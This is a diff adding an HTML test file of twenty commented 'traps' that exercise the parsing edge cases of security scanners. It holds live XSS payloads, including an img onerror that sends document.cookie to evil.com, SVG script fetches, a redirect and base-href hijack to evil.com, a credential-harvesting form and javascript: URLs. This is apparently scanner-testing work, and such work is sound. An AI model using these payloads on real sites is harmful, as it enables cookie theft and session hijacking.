@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Parsing Ambiguity Test</title>
+    <!-- 陷阱1：无引号属性值 + 相邻属性（规范允许，但易混淆） -->
+    <meta http-equiv="refresh" content=0;url=//evil.com/?x=1&y=2>
+    
+    <!-- 陷阱2：标签名大小写混合（规范允许，但扫描器可能归一化失败） -->
+    <MeTa http-equiv="Content-Security-Policy" content="default-src 'self'">
+    
+    <!-- 陷阱3：属性名大小写混合 + 重复属性（后者覆盖前者，但扫描器可能只扫第一个） -->
+    <base href="https://trusted.cdn.com/" HREF="https://evil.com/">
+    
+    <!-- 陷阱4：空属性值（规范允许，但语义模糊） -->
+    <form action="" method="post">
+    
+    <!-- 陷阱5：未闭合的标签（HTML5容错，但DOM结构改变） -->
+    <div>
+        <p>正常文本
+        <img src=x onerror=fetch('//evil.com/'+document.cookie)>
+        <p>另一段文本
+    
+    <!-- 陷阱6：实体编码混淆（扫描器可能解码，也可能不解码） -->
+    <a href="&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;">Click</a>
+    
+    <!-- 陷阱7：注释中的伪代码（扫描器可能忽略，但浏览器可能解析） -->
+    <!--[if IE]> <script src="//evil.com/ie.js"></script> <![endif]-->
+    
+    <!-- 陷阱8：空src属性（浏览器会请求当前页面，造成信息泄露） -->
+    <script src=""></script>
+    <img src="">
+    
+    <!-- 陷阱9：data:*协议混淆（规范允许，但常被用于XSS） -->
+    <object data="data:text/html,<script>alert(1)</script>"></object>
+    
+    <!-- 陷阱10：非标准但被容忍的属性值 -->
+    <img src=javascript:alert(1)>
+    
+</head>
+<body>
+    <!-- 陷阱11：嵌套表单（HTML5禁止，但浏览器容错） -->
+    <form>
+        <form action="//evil.com/harvest">
+            <input type="submit">
+        </form>
+    </form>
+    
+    <!-- 陷阱12：SVG内嵌XML实体（扫描器可能不深入解析SVG内部） -->
+    <svg>
+        <script>fetch('//evil.com/svg')</script>
+        <image href="//evil.com/steal.svg" />
+    </svg>
+    
+    <!-- 陷阱13：MathML实体注入（类似SVG，扫描器覆盖可能不足） -->
+    <math>
+        <mtext>&#x1D4B8;</mtext>
+        <maction actiontype="statusline#//evil.com/mathml">Hover</maction>
+    </math>
+    
+    <!-- 陷阱14：非标准但广泛支持的实体 -->
+    &hellip;
+    &copy;
+    
+    <!-- 陷阱15：利用浏览器对无效URL的修复机制 -->
+    <a href="///evil.com">Link</a>
+    <a href="////evil.com">Link2</a>
+    
+    <!-- 陷阱16：利用字符集推断（老浏览器特性，现代扫描器可能忽略） -->
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-7">
+    
+    <!-- 陷阱17：利用空格/换行混淆属性边界 -->
+    <img
+        src
+        =
+        x
+        onerror
+        =
+        alert(1)
+    >
+    
+    <!-- 陷阱18：利用标签名前缀混淆 -->
+    <xss:script>alert(1)</xss:script>
+    
+    <!-- 陷阱19：利用属性名前缀混淆 -->
+    <img xss:src="javascript:alert(1)">
+    
+    <!-- 陷阱20：利用DOCTYPE大小写混淆 -->
+    <!DoCtYpE hTmL>
+</body>
+</html>
